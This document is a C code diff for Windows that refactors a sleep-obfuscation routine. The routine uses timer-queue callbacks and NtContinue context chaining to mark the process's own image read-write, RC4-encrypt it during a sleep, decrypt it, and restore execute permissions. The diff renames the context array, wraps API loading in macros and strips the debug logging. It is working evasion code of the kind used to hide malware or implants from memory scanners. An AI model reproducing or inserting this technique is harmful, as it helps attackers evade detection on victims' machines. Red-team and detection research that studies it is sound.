@@ -9,39 +9,30 @@ VOID RC4SleepObfuscation
 {
 
 	CONTEXT ThreadContext		= { 0 };
-	CONTEXT ROP[6]				= { 0 };
+	CONTEXT SleepObf[6]			= { 0 };
 
 	HANDLE	TimerHandle			= NULL;
 	HANDLE	QueueHandle			= NULL;
 	HANDLE	EventHandle			= NULL;
 
-	DWORD	ImageSize			= 0;
 	DWORD	OldProtection		= 0;
 	DWORD	Time				= 0;
 
-	PVOID	ImageBase			= NULL;
-	PVOID	NtContinue			= NULL;
-	PVOID	SystemFunction032	= NULL;
+	LOADAPI(PVOID, NtContinue, "Ntdll");
+	LOADAPI(PVOID, SystemFunction032, "Advapi32");
 
-	USTRING DataBuf = { 0 };
-	USTRING KeyBuf = { 0 };
+	PVOID	ImageBase	= GetModuleHandle(NULL);
+	DWORD	ImageSize	= ((PIMAGE_NT_HEADERS64)((ULONG_PTR)ImageBase + ((PIMAGE_DOS_HEADER)ImageBase)->e_lfanew))->OptionalHeader.SizeOfImage;
 
-	CHAR Key[16] = { 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55 };
 
-	NtContinue = GetProcAddress(GetModuleHandleA("Ntdll"), "NtContinue");
-	SystemFunction032 = GetProcAddress(LoadLibraryA("Advapi32"), "SystemFunction032");
+	BYTE	Rc4Key[16]	= { 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55, 0x55 };
+	USTRING Key			= { .Buffer = (PUCHAR)&Rc4Key };		Key.Length	= Key.MaximumLength		= sizeof(Rc4Key);
+	USTRING Data		= { .Buffer = (PUCHAR)ImageBase };		Data.Length = Data.MaximumLength	= ImageSize;
 
-	ImageBase = GetModuleHandle(NULL);
-	ImageSize = ((PIMAGE_NT_HEADERS64)((ULONG_PTR)ImageBase + ((PIMAGE_DOS_HEADER)ImageBase)->e_lfanew))->OptionalHeader.SizeOfImage;
-
-	KeyBuf.Buffer = Key;
-	KeyBuf.Length = KeyBuf.MaximumLength = sizeof(Key);
-
-	DataBuf.Buffer = ImageBase;
-	DataBuf.Length = DataBuf.MaximumLength = ImageSize;
 
 	EventHandle = CreateEventW(0, 0, 0, 0);
 	QueueHandle = CreateTimerQueue();
+
 
 	if (CreateTimerQueueTimer(&TimerHandle, QueueHandle, (WAITORTIMERCALLBACK)RtlCaptureContext, &ThreadContext, 0, 0, WT_EXECUTEINTIMERTHREAD))
 	{
@@ -50,42 +41,28 @@ VOID RC4SleepObfuscation
 
 		for (int i = 0; i < 6; i++)
 		{
-			RtlCopyMemory(&ROP[i], &ThreadContext, sizeof(CONTEXT));
-			ROP[i].Rsp -= sizeof(PVOID);
+			RtlCopyMemory(&SleepObf[i], &ThreadContext, sizeof(CONTEXT));
+			SleepObf[i].Rsp -= sizeof(PVOID);
 		}
 
-		EasyRop4(ROP, 0, VirtualProtect, ImageBase, ImageSize, PAGE_READWRITE, &OldProtection);
+		SETUP_ARGS4(SleepObf, 0, VirtualProtect, ImageBase, ImageSize, PAGE_READWRITE, &OldProtection);
 
-		INFO("Current Protection: PAGE_READWRITE");
+		SETUP_ARGS2(SleepObf, 1, SystemFunction032, &Data, &Key);
 
-		EasyRop2(ROP, 1, SystemFunction032, &DataBuf, &KeyBuf);
+		SETUP_ARGS2(SleepObf, 2, WaitForSingleObject, NtCurrentProcess(), SleepTime);
 
-		INFO("Encryption Completed!");
+		SETUP_ARGS2(SleepObf, 3, SystemFunction032, &Data, &Key);
 
-		EasyRop2(ROP, 2, WaitForSingleObject, NtCurrentProcess(), SleepTime);
+		SETUP_ARGS4(SleepObf, 4, VirtualProtect, ImageBase, ImageSize, PAGE_EXECUTE_READWRITE, &OldProtection);
 
-		INFO("Sleeping for %d seconds", (SleepTime / 1000));
-
-		EasyRop2(ROP, 3, SystemFunction032, &DataBuf, &KeyBuf);
-
-		INFO("Decryption Completed!");
-
-		EasyRop4(ROP, 4, VirtualProtect, ImageBase, ImageSize, PAGE_EXECUTE_READWRITE, &OldProtection);
-
-		INFO("Current Protection: PAGE_EXECUTE_READWRITE");
-
-		EasyRop1(ROP, 5, SetEvent, EventHandle);
+		SETUP_ARGS1(SleepObf, 5, SetEvent, EventHandle);
 
 		for (int i = 0; i < 6; i++)
 		{
-			CreateTimerQueueTimer(&TimerHandle, QueueHandle, NtContinue, &ROP[i], Time += 100, 0, WT_EXECUTEINTIMERTHREAD);
+			CreateTimerQueueTimer(&TimerHandle, QueueHandle, NtContinue, &SleepObf[i], Time += 100, 0, WT_EXECUTEINTIMERTHREAD);
 		}
 
-		INFO("Waiting for Event...");
-
 		WaitForSingleObject(EventHandle, INFINITE);
-
-		INFO("Event Done!");
 
 	}
 
